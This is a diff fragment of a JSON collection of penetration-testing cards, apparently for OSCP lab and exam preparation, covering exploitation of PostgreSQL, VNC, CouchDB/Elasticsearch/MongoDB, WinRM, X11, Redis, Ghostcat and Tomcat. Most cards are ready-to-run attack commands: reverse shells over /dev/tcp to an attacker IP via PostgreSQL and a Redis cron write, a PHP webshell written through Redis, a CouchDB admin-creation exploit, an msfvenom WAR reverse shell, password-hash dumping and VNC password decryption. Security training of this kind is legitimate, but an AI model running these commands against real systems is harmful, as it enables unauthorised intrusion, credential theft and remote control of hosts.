+    "set": "done_none",
+    "when": "Every route here was tried and the service gives nothing"
+   },
+   {
+    "set": "working",
+    "when": "A route is open and you are still working it"
+   },
+   {
+    "set": "blocked",
+    "when": "The route exists but you are missing the credential or access it needs"
+   }
+  ],
+  "prereqs": [
+   {
+    "text": "5432 open on this host",
+    "need": "scan"
+   },
+   {
+    "text": "A PostgreSQL credential",
+    "need": "creds"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-svc-postgres",
+    "title": "PostgreSQL enumeration (5432)",
+    "why": "what this card consumes - run it first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"COPY (SELECT '') TO PROGRAM 'bash -c \\\"bash -i >& /dev/tcp/<KALI_IP>/4444 0>&1\\\"';\"",
+    "explanation": "Straight to a reverse shell, no table needed. Start your listener first"
+   },
+   {
+    "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"SELECT * FROM pg_shadow;\"",
+    "explanation": "Hashes for every role. md5 here is md5 of password+username, so hashcat needs mode 11100 and the username"
+   }
+  ],
+  "priority": 22
+ },
+ {
+  "id": "v6-exp-vnc",
+  "phase": "Standalone: Service Exploitation",
+  "kind": "check",
+  "env": "kali",
+  "title": "VNC exploitation - stored passwords and open desktops (5900+)",
+  "objective": "Get onto a VNC desktop, either because it has no password or because you recovered and decrypted a stored one.",
+  "description": "VNC passwords are stored with a fixed DES key, so any passwd file you can read is a password you can recover. Some VNC servers have no password at all.",
+  "ports": [
+   "5900"
+  ],
+  "commands": [
+   {
+    "cmd": "vncviewer $IP::5900",
+    "explanation": "The direct attempt. A server with no authentication connects straight to the desktop"
+   },
+   {
+    "cmd": "nmap -Pn --script vnc-info,realvnc-auth-bypass -p 5900 $IP",
+    "explanation": "Reports the authentication types and checks the RealVNC 4.1.0 and 4.1.1 bypass"
+   },
+   {
+    "cmd": "vncpwd ./recovered.passwd",
+    "explanation": "Decrypt a stored password file taken from a share or a home directory - the key is fixed and public"
+   },
+   {
+    "cmd": "hydra -P /usr/share/wordlists/rockyou.txt -s 5900 $IP vnc",
+    "explanation": "VNC has no username, so this is a password-only run and is faster than it looks"
+   }
+  ],
+  "expected": "vncviewer either opens a desktop window, prompts for a password, or prints No matching security types. The nmap scripts print the security types and a VULNERABLE block if the bypass applies. hydra prints a password line on success.",
+  "interpretation": "A VNC session usually lands you on a desktop that is already logged in, which makes it one of the few services where access and privilege arrive together - check what user owns that desktop immediately, because on lab boxes it is frequently root or an administrator. The stored password file is the route worth remembering: .vnc/passwd in a home directory, or the equivalent registry value on Windows, is encrypted with the fixed DES key e84ad660c4721ae0, published years ago, so recovering it is instant. That file turns up in NFS and SMB shares often enough to be worth grepping for by name. There is no username, so brute forcing is a single dimension and completes far faster than an SSH run would - it is one of the few places a wordlist is a reasonable exam choice. vncpwd is not installed here; the same decryption is a few lines of Python, or use the metasploit module if your one allowed use is still unspent.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "You got code execution, a file read or a credential out of the service"
+   },
+   {
+    "set": "done_none",
+    "when": "Every route here was tried and the service gives nothing"
+   },
+   {
+    "set": "working",
+    "when": "A route is open and you are still working it"
+   },
+   {
+    "set": "blocked",
+    "when": "The route exists but you are missing the credential or access it needs"
+   }
+  ],
+  "prereqs": [
+   {
+    "text": "5900 or a nearby port open on this host",
+    "need": "scan"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-sa-14d",
+    "title": "VNC enumeration (5900+)",
+    "why": "what this card consumes - run it first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "echo -n e84ad660c4721ae0 | xxd -r -p > /tmp/vnckey && openssl enc -des-cbc -d -nopad -K e84ad660c4721ae0 -iv 0000000000000000 -in recovered.passwd",
+    "explanation": "The fixed VNC key is e84ad660c4721ae0 and has been public for years - any passwd file you can read is a password you have"
+   }
+  ],
+  "install": "vncviewer is installed. vncpwd is not packaged on this box - decrypt a recovered passwd file with a short Python script or an online-free local tool.",
+  "priority": 29
+ },
+ {
+  "id": "v6-exp-nosql",
+  "phase": "Standalone: Service Exploitation",
+  "kind": "check",
+  "env": "kali",
+  "title": "NoSQL exploitation - CouchDB, Elasticsearch and MongoDB (5984, 9200, 27017)",
+  "objective": "Read what these datastores hold without a credential, and check the two that have real remote code execution paths.",
+  "description": "All three are frequently exposed with no authentication. CouchDB and Elasticsearch have well-known code execution routes; MongoDB mostly pays in credentials you then use elsewhere.",
+  "ports": [
+   "5984",
+   "9200",
+   "27017"
+  ],
+  "commands": [
+   {
+    "cmd": "curl -s http://$IP:9200/_cat/indices?v && curl -s \"http://$IP:9200/_search?pretty&size=20\"",
+    "explanation": "Elasticsearch has no auth by default. List the indices then read documents straight out of them"
+   },
+   {
+    "cmd": "curl -s http://$IP:5984/_all_dbs && curl -s http://$IP:5984/_users/_all_docs?include_docs=true",
+    "explanation": "CouchDB database list and the user documents, which carry password hashes"
+   },
+   {
+    "cmd": "curl -s -X PUT http://$IP:5984/_users/org.couchdb.user:hax -H \"Content-Type: application/json\" -d '{\"type\":\"user\",\"name\":\"hax\",\"roles\":[\"_admin\"],\"roles\":[],\"password\":\"hax\"}'",
+    "explanation": "CVE-2017-12635 - the duplicate roles key makes CouchDB admit an admin. Check the version first"
+   },
+   {
+    "cmd": "searchsploit couchdb elasticsearch mongodb",
+    "explanation": "Version-specific routes, which is how most of these end up being exploited"
+   }
+  ],
+  "expected": "The Elasticsearch calls print an index table and a JSON hit list. CouchDB prints a JSON array of database names and a rows array of user documents. A successful PUT returns a JSON ok true with the new id. searchsploit prints a results table.",
+  "interpretation": "Read before you exploit: all three of these are data stores, and on a lab box the data is usually the point. Elasticsearch indices and CouchDB databases have handed over application credentials, password hashes and personal data that resolve the machine without any exploit at all. CouchDB is the one with a clean code execution path - CVE-2017-12635 creates an admin, and from there the _config endpoint runs a command through an os_daemon or a query server. That only applies to 1.x and 2.x before 2.1.1, so check the version from the root endpoint first. Elasticsearch RCE is real but confined to very old 1.x builds through the Groovy and MVEL script endpoints - searchsploit will tell you quickly whether the version qualifies. MongoDB has no equivalent: treat it as a credential source, dump the databases, and spend the time you saved elsewhere. There is no mongo client installed here, so read it over the HTTP interface or install one deliberately.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "You got code execution, a file read or a credential out of the service"
+   },
+   {
+    "set": "done_none",
+    "when": "Every route here was tried and the service gives nothing"
+   },
+   {
+    "set": "working",
+    "when": "A route is open and you are still working it"
+   },
+   {
+    "set": "blocked",
+    "when": "The route exists but you are missing the credential or access it needs"
+   }
+  ],
+  "prereqs": [
+   {
+    "text": "5984, 9200 or 27017 open on this host",
+    "need": "scan"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-svc-nosql",
+    "title": "Elasticsearch / MongoDB / CouchDB enumeration (9200, 27017, 5984)",
+    "why": "what this card consumes - run it first"
+   }
+  ],
+  "install": "No mongosh or mongo client is installed. Elasticsearch and CouchDB are worked over HTTP with curl, which is present.",
+  "priority": 25
+ },
+ {
+  "id": "v6-exp-winrm",
+  "phase": "Standalone: Service Exploitation",
+  "kind": "check",
+  "env": "kali",
+  "title": "WinRM exploitation - cashing in a Windows credential (5985, 5986)",
+  "objective": "Get an interactive Windows session with a credential or hash you already hold.",
+  "description": "WinRM is not really attacked, it is used. If an account is in Remote Management Users or is a local administrator, evil-winrm turns a password or an NT hash into a working PowerShell session.",
+  "ports": [
+   "5985",
+   "5986"
+  ],
+  "commands": [
+   {
+    "cmd": "nxc winrm $IP -u users.txt -p <PASS> --continue-on-success",
+    "explanation": "Test the whole user list before committing to a session. Pwn3d! marks the accounts that will actually log in"
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
+    "explanation": "The session itself. This is a real PowerShell prompt, not a reverse shell, so it survives and scrolls properly"
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u '<USER>' -H '<NTHASH>'",
+    "explanation": "Pass the hash. No cracking needed - the NT hash alone is enough for WinRM"
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u <USER> -p <PASS> -s ./scripts/",
+    "explanation": "Mount a local script directory so you can load winPEAS or PowerView straight into memory"
+   }
+  ],
+  "expected": "nxc prints one line per account: [-] for a refusal, [+] for a valid login and [+] ... Pwn3d! for one that can execute. evil-winrm prints an Evil-WinRM shell banner then a PS prompt. A refusal prints an WinRMAuthorizationError 401.",
+  "interpretation": "The important distinction is between a valid credential and a usable one. nxc shows both: a bare [+] means the password is correct but the account is not permitted to use WinRM, which is still a real finding and still worth carrying to the rest of the set, while Pwn3d! means you have a shell waiting. Prefer this over a reverse shell whenever it is available - the session is stable, it handles output properly, it uploads and downloads with a built-in command, and the -s flag loads PowerShell tooling into memory without ever writing it to disk, which sidesteps most of the antivirus friction. Pass the hash works here without any special flag, so an NT hash from a dumped SAM or from secretsdump goes straight in with -H and does not need cracking first. If 5985 is open and nothing you hold is accepted, that is a clear signal to go back for a credential rather than to attack the service, because WinRM itself has nothing to exploit. Give -H the NT half only. Unlike the impacket tools, evil-winrm does not want the LM:NT pair, and pasting the full pair is a silent failure. If 5985 refuses the connection, try 5986 with -S before deciding the credential is bad.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "You got code execution, a file read or a credential out of the service"
+   },
+   {
+    "set": "done_none",
+    "when": "Every route here was tried and the service gives nothing"
+   },
+   {
+    "set": "working",
+    "when": "A route is open and you are still working it"
+   },
+   {
+    "set": "blocked",
+    "when": "The route exists but you are missing the credential or access it needs"
+   }
+  ],
+  "prereqs": [
+   {
+    "text": "5985 or 5986 open on this host",
+    "need": "scan"
+   },
+   {
+    "text": "A Windows credential or NT hash",
+    "need": "creds"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-sa-14c",
+    "title": "WinRM enumeration (5985, 5986)",
+    "why": "what this card consumes - run it first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>' -S",
+    "explanation": "SSL on 5986. If 5985 refuses the connection outright, try this before concluding the credential is wrong"
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>' -c cert.pem -k key.pem -S",
+    "explanation": "Certificate authentication, for a host that will not take a password over WinRM"
+   }
+  ],
+  "priority": 26
+ },
+ {
+  "id": "v6-exp-x11",
+  "phase": "Standalone: Service Exploitation",
+  "kind": "check",
+  "env": "kali",
+  "title": "X11 exploitation - keystrokes and screenshots from an open display (6000-6010)",
+  "objective": "Turn an unauthenticated X display into what the logged-in user is seeing and typing.",
+  "description": "An X server with access control disabled lets any host on the network read its screen and inject input. On a box where someone is logged in, that is a credential capture.",
+  "ports": [
+   "6000"
+  ],
+  "commands": [
+   {
+    "cmd": "xdpyinfo -display $IP:0",
+    "explanation": "Confirm the display accepts you. No authorisation protocol specified means access control is off"
+   },
+   {
+    "cmd": "xwd -root -display $IP:0 -out /tmp/x11.xwd && convert /tmp/x11.xwd /tmp/x11.png",
+    "explanation": "Screenshot the whole desktop. Open the png and read what is on screen"
+   },
+   {
+    "cmd": "xdotool -display $IP:0 key --window root ctrl+alt+t",
+    "explanation": "Inject input. A terminal you open on their desktop is a shell, though a very visible one"
+   },
+   {
+    "cmd": "xwininfo -root -tree -display $IP:0",
+    "explanation": "List every window with its title - often enough on its own to name the application holding the credential"
+   }
+  ],
+  "expected": "xdpyinfo prints a long display capability dump on success, or No protocol specified / cannot open display on failure. xwd writes a file you convert and view. xwininfo prints an indented window tree with titles.",
+  "interpretation": "The screenshot is the fastest payoff and the one to take first - a terminal, a password manager or a logged-in application visible on screen frequently resolves the box without any further work. Reading keystrokes is the stronger attack but needs a key logger rather than xdotool, and xspy is not installed here, so plan on the screenshot and the window tree as your realistic routes. Input injection works but is loud in a way that matters even in a lab: you are typing on somebody else’s visible desktop, and on the exam the box may be scripted to react. Use it only when you have a specific thing to type. If xdpyinfo is refused, access control is on and there is nothing further here without a cookie from the filesystem - note it and move on rather than grinding.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "You got code execution, a file read or a credential out of the service"
+   },
+   {
+    "set": "done_none",
+    "when": "Every route here was tried and the service gives nothing"
+   },
+   {
+    "set": "working",
+    "when": "A route is open and you are still working it"
+   },
+   {
+    "set": "blocked",
+    "when": "The route exists but you are missing the credential or access it needs"
+   }
+  ],
+  "prereqs": [
+   {
+    "text": "6000-6010 open on this host",
+    "need": "scan"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-svc-x11",
+    "title": "X11 enumeration (6000-6010)",
+    "why": "what this card consumes - run it first"
+   }
+  ],
+  "install": "xdotool, xwd and xwininfo are present. xspy for keystroke capture is not installed and has no Kali package.",
+  "priority": 19
+ },
+ {
+  "id": "v6-exp-redis",
+  "phase": "Standalone: Service Exploitation",
+  "kind": "check",
+  "env": "kali",
+  "title": "Redis exploitation - writing a key into a file that runs (6379)",
+  "objective": "Turn an unauthenticated Redis into a file write, and that write into an SSH key or a webshell.",
+  "description": "Redis saves its database to a path you control. Set the path to a directory that matters, set a key to your payload, and the save writes your content to disk as the redis user.",
+  "ports": [
+   "6379"
+  ],
+  "commands": [
+   {
+    "cmd": "redis-cli -h $IP info server",
+    "explanation": "Confirm no authentication and read the version and config file path. NOAUTH means you need a password first"
+   },
+   {
+    "cmd": "redis-cli -h $IP config get dir",
+    "explanation": "Where saves currently land, and whether you are allowed to change it. A refusal ends the write route here"
+   },
+   {
+    "cmd": "redis-cli -h $IP config set dir /var/www/html && redis-cli -h $IP config set dbfilename s.php && redis-cli -h $IP set x '<?php system($_GET[0]); ?>' && redis-cli -h $IP save",
+    "explanation": "The webshell write in full. Point dir at the webroot you found during web enumeration"
+   },
+   {
+    "cmd": "redis-cli -h $IP config set dir /var/lib/redis/.ssh",
+    "explanation": "The other target: write authorized_keys instead when the redis user has a usable home and SSH is open"
+   }
+  ],
+  "expected": "info server prints a block of version and path fields, or NOAUTH Authentication required. config get dir prints the current directory or an error when config is renamed. Each config set and the final save print OK.",
+  "interpretation": "This is a file write dressed up as a database, so the only real question is where to point it. The webroot is the first choice when a web service is open, because a shell there executes immediately and needs nothing else. The redis user home with an authorized_keys file is the second, and it only pays when SSH is also open and that user has a shell. The RDB file gets a short binary header and footer around your content, which breaks nothing for PHP and nothing for authorized_keys as long as you pad your key with newlines either side. A renamed or disabled CONFIG command ends the write route cleanly - do not grind on it. Fall back to reading the keyspace, because session tokens and cached credentials in Redis have carried boxes on their own. Memcached on 11211 is the same idea with less reach: you can read cached objects, but there is no equivalent write to disk.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "You got code execution, a file read or a credential out of the service"
+   },
+   {
+    "set": "done_none",
+    "when": "Every route here was tried and the service gives nothing"
+   },
+   {
+    "set": "working",
+    "when": "A route is open and you are still working it"
+   },
+   {
+    "set": "blocked",
+    "when": "The route exists but you are missing the credential or access it needs"
+   }
+  ],
+  "prereqs": [
+   {
+    "text": "6379 open on this host",
+    "need": "scan"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-sa-14",
+    "title": "Redis / Memcached / unusual services",
+    "why": "what this card consumes - run it first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "redis-cli -h $IP config set dir /var/spool/cron && redis-cli -h $IP config set dbfilename root && redis-cli -h $IP set x '\\n* * * * * bash -i >& /dev/tcp/<KALI_IP>/4444 0>&1\\n' && redis-cli -h $IP save",
+    "explanation": "Cron write when there is no webroot and no SSH. Needs the redis user to be root, which is common"
+   },
+   {
+    "cmd": "redis-cli -h $IP slaveof <KALI_IP> 6379",
+    "explanation": "Replication attack: serve a rogue master, then MODULE LOAD the .so it replicates. Works when every file-write target is unwritable"
+   },
+   {
+    "cmd": "redis-cli -h $IP --scan --pattern '*'",
+    "explanation": "Read the keyspace before writing anything - session tokens and cached credentials have carried boxes on their own"
+   }
+  ],
+  "priority": 24
+ },
+ {
+  "id": "v6-exp-ajp",
+  "phase": "Standalone: Service Exploitation",
+  "kind": "check",
+  "env": "kali",
+  "title": "AJP / Ghostcat exploitation - reading Tomcat files through 8009",
+  "objective": "Read files out of the Tomcat web application directory through the AJP connector, without any credential.",
+  "description": "Ghostcat, CVE-2020-1938, lets anyone who can reach the AJP port read any file under the web application root. WEB-INF/web.xml is the usual target because it names everything else.",
+  "ports": [
+   "8009"
+  ],
+  "commands": [
+   {
+    "cmd": "searchsploit -m 48143",
+    "explanation": "The Ghostcat read exploit. searchsploit -x 48143 first if you want to read it before running it"
+   },
+   {
+    "cmd": "python3 48143.py -p 8009 -f WEB-INF/web.xml $IP",
+    "explanation": "Read the application descriptor. It names the servlets, the paths and frequently a credential"
+   },
+   {
+    "cmd": "python3 48143.py -p 8009 -f WEB-INF/classes/application.properties $IP",
+    "explanation": "Where database and manager credentials actually live once web.xml points you at them"
+   },
+   {
+    "cmd": "nmap -Pn -sV -p 8009 $IP",
+    "explanation": "Confirm the version first - the fix landed in 9.0.31, 8.5.51 and 7.0.100"
+   }
+  ],
+  "expected": "searchsploit -m copies the script into the current directory. A successful read prints the file contents as XML or key-value text. A patched or wrong path prints an empty response or a connection error. nmap prints the AJP13 service and the Tomcat version.",
+  "interpretation": "This is a file read, not code execution, and the distinction matters for how you spend the next twenty minutes. The exploit as published will also attempt an upload-and-include path to execution, but that needs a file you have already managed to upload somewhere under the application root, which is a separate problem you usually have not solved. So treat the read as the goal and aim it well. WEB-INF/web.xml first, because it is always present and it names the rest of the application; then whatever properties or configuration files it points at, which is where the database password and the Tomcat manager credentials turn up. A manager credential read this way hands you straight to the WAR deployment card, and that pairing - Ghostcat for the credential, manager for the shell - is the intended route on more than one lab box. Check the version before committing. The patch is in 9.0.31, 8.5.51 and 7.0.100, and against a patched connector this costs you time and returns nothing.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "You got code execution, a file read or a credential out of the service"
+   },
+   {
+    "set": "done_none",
+    "when": "Every route here was tried and the service gives nothing"
+   },
+   {
+    "set": "working",
+    "when": "A route is open and you are still working it"
+   },
+   {
+    "set": "blocked",
+    "when": "The route exists but you are missing the credential or access it needs"
+   }
+  ],
+  "prereqs": [
+   {
+    "text": "8009 open on this host",
+    "need": "scan"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-svc-ajp",
+    "title": "AJP / Ghostcat enumeration (8009)",
+    "why": "what this card consumes - run it first"
+   }
+  ],
+  "install": "No NSE script for CVE-2020-1938 ships with this nmap. The exploit-db module 48143 is the practical route and searchsploit is installed.",
+  "priority": 31
+ },
+ {
+  "id": "v6-exp-tomcat",
+  "phase": "Standalone: Service Exploitation",
+  "kind": "check",
+  "env": "kali",
+  "title": "Tomcat exploitation - manager to WAR to shell (8080, 8443)",
+  "objective": "Turn access to the Tomcat manager application into a shell by deploying a WAR you built.",
+  "description": "Tomcat ships with default credentials often enough that the manager application is a standard OSCP foothold. Once you can reach it, deploying a WAR is code execution by design.",
+  "ports": [
+   "8080",
+   "8443"
+  ],
+  "commands": [
+   {
+    "cmd": "curl -s -u <USER>:<PASS> http://$IP:8080/manager/text/list",
+    "explanation": "Confirm the credential and see what is deployed. tomcat/tomcat, tomcat/s3cret and admin/admin are the usual pairs"
+   },
+   {
+    "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST=<KALI_IP> LPORT=<PORT> -f war -o rev.war",
+    "explanation": "Build the WAR. The jsp payload runs inside Tomcat itself and needs nothing installed on the target"
+   },
+   {
+    "cmd": "curl -s -u <USER>:<PASS> --upload-file rev.war \"http://$IP:8080/manager/text/deploy?path=/rev\"",
+    "explanation": "Deploy it. Start your listener before the next step, not after"
+   },
+   {
+    "cmd": "curl -s http://$IP:8080/rev/",
+    "explanation": "Trigger it. The request hangs while your listener catches the shell"
+   }
+  ],
+  "expected": "The list call prints OK followed by a line per application, or a 403 with an access denied page. msfvenom prints the payload size and writes rev.war. The deploy prints OK - Deployed application. The trigger request hangs and your listener prints a connection.",
+  "interpretation": "Check which manager you can reach before you plan: /manager/html is the interface, /manager/text is the scriptable one the commands above use, and /host-manager is a different application with different credentials. A 403 rather than a 401 usually means the manager is restricted by address, which is worth noting as something a pivot might solve later. Default credentials carry this far more often than any exploit. Work through the standard pairs by hand before reaching for a brute force, and check tomcat-users.xml if any file read is available to you anywhere else on the box - it holds the passwords in cleartext. Undeploy your WAR when you are done. It is good practice, it keeps the box usable for the next thing you try, and on the exam it keeps your own report accurate. If the manager is unreachable, this card is finished but Tomcat is not - check the version for the path traversal and deserialisation CVEs, and check AJP on 8009 separately.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "You got code execution, a file read or a credential out of the service"
+   },
+   {
+    "set": "done_none",
+    "when": "Every route here was tried and the service gives nothing"
+   },
+   {
+    "set": "working",
+    "when": "A route is open and you are still working it"
+   },
+   {
+    "set": "blocked",
+    "when": "The route exists but you are missing the credential or access it needs"
+   }
+  ],
+  "prereqs": [
+   {
+    "text": "A Tomcat instance found on a web port",
+    "need": "scan"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-sa-14g",
+    "title": "Tomcat manager (8080, 8443)",
+    "why": "what this card consumes - run it first"
+   }
   ],
   "priority": 30
  },
